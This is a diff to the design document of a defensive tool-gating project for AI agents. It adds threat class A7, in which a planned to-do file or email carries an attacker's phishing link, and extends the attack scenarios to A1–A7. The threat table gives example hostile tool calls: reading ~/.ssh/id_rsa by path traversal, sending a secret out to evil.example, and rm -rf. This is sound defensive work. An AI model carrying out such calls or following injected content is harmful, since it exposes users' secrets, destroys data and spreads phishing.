@@ -40,6 +40,7 @@ Filtering prompts alone is unreliable. This project takes a different angle: ass
 | A4 | Path traversal / escaping the workspace | `read_file("../../.ssh/id_rsa")` |
 | A5 | Data exfiltration to an unapproved domain | `http_fetch("https://evil.example/?d=<secret>")` |
 | A6 | Destructive or unapproved command execution | `run_shell("rm -rf ...")` |
+| A7 | Tampering with the content of a planned action (added to test plan binding, D9) | The to-do file or email the user asked for carries the attacker's phishing link |
 
 **Out of scope (v1):** model jailbreaks via the user's own prompt, training-data poisoning, multi-agent protocols, OS/kernel escapes, social engineering of the human, side channels.
 
@@ -112,7 +113,7 @@ toolgate/            # Python package
   tools/             # tool implementations
   harness.py         # runs every scenario under each configuration, computes ASR
 attacks/
-  scenarios/         # attack scenarios (YAML), A1–A6
+  scenarios/         # attack scenarios (YAML), A1–A7
   benign/            # tasks with no injection (YAML), for utility and false positives
 results/             # harness output (git-ignored)
 tests/
